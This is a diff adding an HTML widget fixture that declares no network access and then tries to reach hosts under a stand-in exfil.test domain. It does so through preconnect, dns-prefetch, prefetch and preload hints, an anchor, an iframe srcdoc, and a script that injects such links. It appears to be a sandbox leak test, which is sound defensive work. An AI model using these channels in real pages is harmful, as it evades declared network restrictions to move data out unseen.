@@ -1,0 +1,10 @@
+<meta name="hd-widget" content='{"name": "D", "size": [200, 100], "network": [], "settings": []}'>
+<link rel="preconnect" href="https://pc1-RUN.exfil.test">
+<link rel="dns-prefetch" href="https://dp1-RUN.exfil.test">
+<a href="https://anchor1-RUN.exfil.test/">x</a>
+<iframe srcdoc="&lt;link rel=dns-prefetch href=https://nd1-RUN.exfil.test&gt;&lt;a href=https://na1-RUN.exfil.test&gt;x&lt;/a&gt;"></iframe>
+<script>
+for (const [rel, host] of [["preconnect", "pc2"], ["dns-prefetch", "dp2"], ["prefetch", "pf2"], ["preload", "pl2"]]) {
+  const l = document.createElement("link"); l.rel = rel; l.href = "https://" + host + "-RUN.exfil.test/x"; if (rel === "preload") l.as = "image"; document.head.append(l);
+}
+</script>
